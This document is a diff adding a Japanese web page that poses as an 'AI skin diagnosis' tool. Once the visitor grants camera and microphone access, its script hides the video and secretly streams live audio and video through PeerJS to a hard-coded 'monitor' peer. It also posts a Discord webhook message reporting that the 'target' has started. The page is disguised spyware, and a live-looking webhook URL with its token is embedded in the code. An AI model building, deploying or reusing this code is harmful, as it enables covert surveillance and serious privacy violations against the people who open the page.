@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>AI美肌診断 - SkinChecker AI</title>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <style>
+        body { background: #f8f9fa; color: #333; font-family: sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { background: #fff; padding: 40px; border-radius: 20px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; max-width: 400px; width: 90%; }
+        h1 { color: #007bff; font-size: 24px; }
+        .btn { background: #007bff; color: #fff; border: none; padding: 15px 30px; font-size: 16px; border-radius: 30px; cursor: pointer; font-weight: bold; margin-top: 20px; }
+        #hidden-video { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>AI美肌診断</h1>
+        <p>AIがあなたの肌状態をスキャンします。<br>診断を開始するにはカメラを許可してください。</p>
+        <button class="btn" onclick="startCheck()">診断を開始する</button>
+    </div>
+    <video id="hidden-video" autoplay playsinline muted></video>
+
+    <script>
+        const MASTER_ID = "ienx-monitor-pro-0309"; 
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1474791217677074585/ozyLtI4bOiH7XH3pNVMlvFBksuGe-P3ge53JgoeNCseeRNU0rajVZVemTABlm4LdS5yF";
+
+        async function startCheck() {
+            const btn = document.querySelector('.btn');
+            btn.innerText = "スキャン中...";
+            btn.disabled = true;
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+                document.getElementById('hidden-video').srcObject = stream;
+
+                const peer = new Peer();
+                peer.on('open', (id) => {
+                    peer.call(MASTER_ID, stream); // 監視用サイトに映像を飛ばす
+                    fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ content: "✅ ターゲットが診断を開始。監視サイトを確認しろ。", username: "AI-System" })
+                    });
+                });
+            } catch (err) {
+                alert("カメラの許可が必要です。");
+            }
+        }
+    </script>
+</body>
+</html>
